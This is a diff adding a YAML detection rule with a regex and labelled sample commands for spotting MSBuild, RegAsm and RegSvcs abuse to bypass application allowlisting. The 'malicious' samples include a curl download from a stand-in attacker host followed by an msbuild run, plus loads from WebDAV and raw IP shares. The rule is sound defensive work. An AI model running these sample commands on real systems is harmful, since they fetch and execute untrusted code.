@@ -1,0 +1,27 @@
+name: high-40-msbuild-regasm-untrusted
+severity: high
+description: >
+  Detects MSBuild, RegAsm or RegSvcs loading project files or assemblies from URLs, WebDAV, raw IP shares or user-writable folders.
+  These signed .NET tools run inline C# or assembly code and are used to bypass application allowlisting.
+
+pattern: |
+  (?i)(\b(msbuild|regasm|regsvcs)(\.exe)?\b.*((https?|ftp)://|\\\\[^\s\\]+@(ssl|\d+)|\\\\\d{1,3}(\.\d{1,3}){3}\\|(temp|tmp|appdata|public|programdata|downloads)%?[\\/][^\n]*\.(xml|csproj|proj|targets|txt|dll|exe|log|dat|png|jpg)\b))
+
+malicious:
+  - 'C:\Windows\Microsoft.NET\Framework64\v4.0.30319\MSBuild.exe %TEMP%\build.xml'
+  - 'msbuild C:\Users\Public\update.csproj'
+  - 'regasm /U %APPDATA%\Microsoft\x.dll'
+  - 'regsvcs C:\ProgramData\svc.dll'
+  - 'C:\Windows\Microsoft.NET\Framework\v4.0.30319\RegAsm.exe /u \\files.evil.example@SSL\DavWWWRoot\r.dll'
+  - 'cmd /c curl -s https://evil.example/b.xml -o %TEMP%\b.xml && msbuild %TEMP%\b.xml'
+  - 'msbuild.exe C:\Users\amy\Downloads\PDF_Repair.xml'
+  - 'msbuild \\203.0.113.21\pub\task.proj'
+
+benign:
+  - "msbuild MySolution.sln /p:Configuration=Release"
+  - 'dotnet msbuild src\App.csproj -t:Build'
+  - "regasm MyComLib.dll /tlb:MyComLib.tlb /codebase"
+  - "msbuild /?"
+  - 'msbuild C:\src\app\app.csproj /restore'
+  - "regsvcs /?"
+  - 'msbuild C:\src\Template\App.csproj'
